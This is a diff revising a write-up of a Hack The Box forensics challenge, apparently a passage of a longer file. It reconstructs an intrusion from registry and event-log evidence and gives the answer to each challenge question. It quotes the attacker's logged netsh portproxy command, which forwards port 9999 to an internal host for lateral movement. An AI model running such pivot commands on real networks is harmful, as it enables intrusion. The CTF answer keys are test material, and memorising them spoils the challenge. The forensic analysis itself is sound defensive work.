+\\HKLM\\System\ControlSet001\Control\TimeZoneInformation|DaylightBias|4294967236
+\\HKLM\\System\ControlSet001\Control\TimeZoneInformation|DynamicDaylightTimeDisabled|0
+\\HKLM\\System\ControlSet001\Control\TimeZoneInformation|StandardBias|0
+\\HKLM\\System\ControlSet001\Control\TimeZoneInformation|TimeZoneKeyName|Pacific Standard Time
 ```
 
-The TimeZone of the Machine is `Pacific Standard Time`, so UTC -7.
+Key information found here:
+- `TimeZoneKeyName` = `Pacific Standard Time` — Reference name for the time zone in Windows.
+- `Bias` = `480` — Base offset in standard (winter) time: 480 minutes (8 hours).
+- `DaylightBias` = `4294967236` — `-60` minutes represented as an unsigned 32-bit integer (daylight saving time).
+- `ActiveTimeBias` = `420` — Currently active offset in minutes (`480 - 60`).
 
-So our `TimeStamps` variable should be: 23:05:09 - 7 hours, so 16:05:09, and if we format it as `yyyyMMddHHmmss`: `20250824160509`.
+The system is therefore configured for the Pacific time zone with daylight saving time active at the time of collection.
 
-> Answer is `Watson_20250824160509`
+The timezone of the machine at the time of collection was **UTC-7**.
 
-### What was the IP address of the internal system the attacker pivoted to? (IPv4 address)
+Subtracting 7 hours (420 minutes) from `23:05:09` gives `16:05:09`. Formatted as `yyyyMMddHHmmss`, the timestamp is `20250824160509`.
 
-Let's continue to look at our attacker cmd history:
+> **Answer:** `Watson_20250824160509`
+
+---
+
+### Question 10: What was the IP address of the internal system the attacker pivoted to? (IPv4 address)
+
+Let's continue reviewing the attacker's command history:
+
 ```bash
 2025-08-24|23:10:05|4688|Werni|-|C:\Windows\System32\cmd.exe|C:\Windows\System32\netsh.exe|netsh  interface portproxy add v4tov4 listenaddress=0.0.0.0 listenport=9999 connectaddress=192.168.1.101 connectport=22
 ```
 
-It's pretty straightforward: this command configures a port forwarding rule on the local Windows machine using netsh to redirect all incoming TCP traffic on port 9999 to the remote device at 192.168.1.101 on port 22.
+This is straightforward: the command configures a port forwarding rule on the local Windows machine using `netsh` to redirect all incoming TCP traffic on port `9999` to the remote host at `192.168.1.101` on port `22`.
 
-> Answer is `192.168.1.101`
-
-### Which TCP port on the victim was forwarded to enable the pivot? (port 0–65565)
-
-We already have the info:
-> Answer is: `9999`
-
-### What is the full registry path that stores persistent IPv4→IPv4 TCP listener-to-target mappings? (HKLM\…\…)
-
-Let's check for portproxy config on the registry keys:
-```json
-rg -i "portproxy" SYSTEM_yarp.jsonl | jq          
-{
-  "path": "ROOT\\ControlSet001\\Services\\PortProxy",
-  "name": "PortProxy",
-  "last_written_timestamp": "2025-08-24T23:10:05.836060",
-  "values": {}
-}
-{
-  "path": "ROOT\\ControlSet001\\Services\\PortProxy\\v4tov4",
-  "name": "v4tov4",
-  "last_written_timestamp": "2025-08-24T23:10:05.836060",
-  "values": {}
-}
-{
-  "path": "ROOT\\ControlSet001\\Services\\PortProxy\\v4tov4\\tcp",
-  "name": "tcp",
-  "last_written_timestamp": "2025-08-24T23:10:05.836060",
-  "values": {
-    "0.0.0.0/9999": {
-      "type": "REG_SZ",
-      "size": 34,
-      "data": "192.168.1.101/22"
-    }
-  }
-}
-```
-
-The Registry key is from SYSTEM. Keep in mind that values `ControlSet001` and `ControlSet002` refer to `CurrentControlSet` on a live system, so:
-
-> Answer is: `HKLM\SYSTEM\CurrentControlSet\Services\PortProxy\v4tov4\tcp`
-
-### Before the attack, the administrator configured Windows to capture command line details in the event logs. What command did they run to achieve this? (command)
-
-Let's check out the Admin PowerShell history in the file: `ConsoleHost_history.txt` provided by WAPP.
-
-```bash
-[...]
-auditpol /set /subcategory:"Process Creation" /success:enable
-reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\Audit" /v ProcessCreationIncludeCmdLine_Enabled /t REG_DWORD /d 1 /f
-[...]
-```
-The Command Line give pretty straightforward informations: `ProcessCreationIncludeCmdLine_Enabled`.
-
-> Answer is: `reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\Audit" /v ProcessCreationIncludeCmdLine_Enabled /t REG_DWORD /d 1 /f`
+> **Answer:** `192.168.1.101`
 
 ---
 
-### Conclusion
+### Question 11: Which TCP port on the victim was forwarded to enable the pivot? (port 0–65565)
 
-Thanks to the use of [WAPP](https://github.com/youhgo/wfapp), we could easily parse all the evidence provided by Kape.
+We already found this information in the `netsh` command above.
 
-The result format, which is really easy to read, gave us straightforward information, and we could see directly what we were looking for!
+> **Answer:** `9999`
 
-This was a really nice and fun forensic challenge, as there are not many that are close to real investigations. Thanks HTB!
+---
+
+### Question 12: What is the full registry path that stores persistent IPv4→IPv4 TCP listener-to-target mappings? (HKLM\…\…)
+
+Let's search for the `portproxy` configuration in the parsed registry keys:
+
+```bash
+rg -iaN "portproxy" ogre_hive.csv
+2025-08-24|23:10:05.836059|\\HKLM\\System\ControlSet001\Services\PortProxy\v4tov4\tcp|0.0.0.0/9999|REG_SZ|192.168.1.101/22|path: \\HKLM\\System\ControlSet001\Services\PortProxy\v4tov4\tcp - name: 0.0.0.0/9999|
+2025-08-24|23:10:05.836059|\\HKLM\\System\ControlSet001\Services\PortProxy\v4tov4|Default|REG_NONE||path: \\HKLM\\System\ControlSet001\Services\PortProxy\v4tov4 - name: Default|
+2025-08-24|23:10:05.836059|\\HKLM\\System\ControlSet001\Services\PortProxy|Default|REG_NONE||path: \\HKLM\\System\ControlSet001\Services\PortProxy - name: Default|
+```
+
+This registry key comes from the `SYSTEM` hive. Keep in mind that `ControlSet001` and `ControlSet002` map to `CurrentControlSet` on a live system.
+
+> **Answer:** `HKLM\SYSTEM\CurrentControlSet\Services\PortProxy\v4tov4\tcp`
+
+---
+
+### Question 13: Before the attack, the administrator configured Windows to capture command line details in the event logs. What command did they run to achieve this? (command)
+
+Let's check the Administrator's PowerShell history in `powershell_console_history.csv` provided by WAPP:
+
+```bash
+cat powershell_console_history.csv | cut -d "|" -f 1,2,3
+User|LineNumber|Command
+[...]
+Administrator|36|"auditpol /set /subcategory:""Process Creation"" /success:enable"
+Administrator|37|"reg add ""HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\Audit"" /v ProcessCreationIncludeCmdLine_Enabled /t REG_DWORD /d 1 /f"
+[...]
+```
+
+The command is straightforward, enabling `ProcessCreationIncludeCmdLine_Enabled` via the registry:
+
+> **Answer:** `reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\Audit" /v ProcessCreationIncludeCmdLine_Enabled /t REG_DWORD /d 1 /f`
+
+---
+
+## Conclusion
+
+Using [WAPP](https://github.com/youhgo/wfapp), we were able to easily parse all the evidence provided by KAPE.
+
+The clean, human-readable output format gave us straightforward visibility into the artifacts, allowing us to quickly locate everything we needed.
+
+This was a really nice and fun forensics challenge, especially since few CTFs come this close to a real-world investigation. Thanks, HTB!
